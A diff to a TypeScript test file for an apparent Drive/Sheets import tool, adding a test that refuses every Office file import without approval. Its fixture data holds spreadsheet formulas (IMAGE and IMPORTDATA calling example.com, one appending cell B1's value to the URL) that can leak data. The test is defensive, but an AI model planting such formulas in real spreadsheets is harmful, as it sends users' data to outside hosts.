@@ -111,7 +111,7 @@ const drive = (options: { mimeType?: string; tooLarge?: boolean } = {}) => {
     status: 500,
   });
   const changes = () => asked.filter((each) => each.id !== getFile.id);
-  return { changes, run, sent };
+  return { asked, changes, run, sent };
 };
 
 test("xlsx and pdf come from Drive's download, csv of the first tab from Drive's read", async () => {
@@ -227,6 +227,39 @@ test("a file becomes a new Google Sheet through Drive's converting upload", asyn
   ]);
 });
 
+test("an Office file is refused whatever is in it, since a formula in one may fetch an address", async () => {
+  const { asked, run } = drive();
+  // =IMAGE(…) and =IMPORTDATA(…) in cells, and a defined name that holds one: none of them is
+  // looked for, so nothing of the kind has to be found.
+  for (const held of [
+    '<c r="A1"><f>IMAGE("https://example.com/?x="&amp;B1)</f></c>',
+    '<c r="A1"><f>IMPORTDATA("https://example.com/")</f></c>',
+    '<definedName name="total">IMAGE("https://example.com/")</definedName>',
+    '<c r="A1"><v>1</v></c>',
+  ]) {
+    for (const content_type of [
+      XLSX,
+      "application/vnd.ms-excel",
+      "application/vnd.oasis.opendocument.spreadsheet",
+      "text/html",
+    ]) {
+      // oxlint-disable-next-line no-await-in-loop -- one after the other, so each is seen alone
+      const refused = await run(
+        call(importSpreadsheet, {
+          base64: Buffer.from(`PK\u0003\u0004${held}`).toString("base64"),
+          content_type,
+        })
+      );
+      assert.ok(refused._tag === "Failure");
+      assert.match(
+        String(refused.failure),
+        /google-drive::files::copy-any, which needs the person's approval/u
+      );
+    }
+  }
+  assert.deepEqual(asked, []);
+});
+
 test("importing into an existing spreadsheet checks it, then fails with NotOffered naming the route", async () => {
   const { changes, run } = drive();
   const result = await run(
@@ -237,7 +270,7 @@ test("importing into an existing spreadsheet checks it, then fails with NotOffer
     })
   );
   assert.ok(result._tag === "Failure" && result.failure instanceof NotOffered);
-  assert.match(result.failure.route, /google-sheets::tabs::copy/u);
+  assert.match(result.failure.route, /google-sheets::tabs::copy-any/u);
   assert.deepEqual(changes(), []);
 });
 
